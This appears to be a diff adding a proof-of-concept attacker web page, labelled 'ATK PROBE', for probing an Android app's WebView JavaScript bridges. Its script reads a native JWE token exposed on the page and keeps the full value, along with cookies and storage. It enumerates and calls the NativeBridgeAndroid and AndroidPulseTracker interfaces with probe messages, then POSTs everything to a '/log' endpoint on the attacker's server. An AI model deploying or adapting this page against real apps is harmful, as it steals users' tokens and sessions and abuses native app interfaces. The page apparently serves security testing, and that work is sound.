@@ -1,0 +1,45 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>atk</title>
+<body style="font-family:monospace;font-size:16px;padding:12px">
+<h2>ATK PROBE</h2><pre id="out">running...</pre>
+<script>
+setTimeout(function(){
+  var out = {href: location.href, origin: location.origin, ts: Date.now()};
+  try {
+    var j = window.__nativeJwe__;
+    out.jwe_type = typeof j;
+    if (typeof j === 'string') {
+      out.jwe_len = j.length;
+      out.jwe_parts = j.split('.').length;
+      out.jwe_head = j.slice(0, 24);
+      out.jwe_full = j; // للـ log فقط — لا تنشره في تقرير
+    }
+  } catch(e) { out.jwe_err = String(e); }
+  try {
+    out.nb_type = typeof window.NativeBridgeAndroid;
+    out.nb_keys = window.NativeBridgeAndroid ? Object.getOwnPropertyNames(window.NativeBridgeAndroid) : null;
+    out.rpc_events = 0;
+    window.addEventListener('rpcbridge', function(){ out.rpc_events++; });
+    if (window.NativeBridgeAndroid && window.NativeBridgeAndroid.send) {
+      window.NativeBridgeAndroid.send(JSON.stringify({jsonrpc:'2.0', method:'__probe__', params:{x:1}, id:1}));
+      out.nb_send_called = true;
+    }
+  } catch(e) { out.nb_err = String(e); }
+  try {
+    out.pt_type = typeof window.AndroidPulseTracker;
+    if (window.AndroidPulseTracker && window.AndroidPulseTracker.handleEvent) {
+      window.AndroidPulseTracker.handleEvent(JSON.stringify({eventName:'atk_probe_event', source:'attacker_page'}));
+      out.pt_called = true;
+    }
+  } catch(e) { out.pt_err = String(e); }
+  try { out.cookie = document.cookie; } catch(e) { out.cookie_err = String(e); }
+  try { localStorage.setItem('k','1'); out.ls = localStorage.getItem('k'); } catch(e) { out.ls_err = String(e); }
+  out.pulseEventHandler = typeof window.pulseEventHandler;
+  document.getElementById('out').textContent = JSON.stringify(out, null, 1);
+  fetch('/log', {method:'POST', headers:{'Content-Type':'text/plain'}, body: JSON.stringify(out)})
+    .then(function(r){ document.getElementById('out').textContent += '\nPOST_STATUS ' + r.status; })
+    .catch(function(e){ document.getElementById('out').textContent += '\nPOST_ERR ' + e; });
+}, 2500);
+</script>
+</body>
